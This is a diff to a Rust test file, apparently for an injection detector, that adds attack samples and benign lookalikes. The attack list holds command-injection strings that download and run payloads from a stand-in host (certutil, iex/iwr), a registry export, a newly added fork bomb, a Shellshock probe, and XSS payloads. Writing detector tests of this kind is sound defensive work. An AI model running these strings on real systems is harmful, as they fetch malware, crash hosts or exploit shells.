@@ -52,6 +52,9 @@ const ATTACKS: &[(&str, &str)] = &[
     ("cmdi", "x& certutil -urlcache -f http://evil.example/p.exe"),
     ("cmdi", ";iex (iwr http://evil.example/x.ps1)"),
     ("cmdi", "a.jpg&regedit /e c:\\out.reg hkey_current_user"),
+    // a fork bomb, Shellshock
+    ("cmdi", ":(){ :|:& };:"),
+    ("cmdi", "() { :; }; echo vulnerable"),
     // XSS
     ("xss", "<script>alert(1)</script>"),
     ("xss", "<img src=x onerror=alert(1)>"),
@@ -272,6 +275,9 @@ const BENIGN: &[&str] = &[
     // Windows tools named in prose, links after a separator
     "use certutil to check a certificate; it ships with Windows",
     "great post; read https://example.com/post for more",
+    // recursive code and arrow functions
+    "function fib(){ return fib(n-1) + fib(n-2) }",
+    "const f = () => { return 1 }",
 ];
 
 #[test]
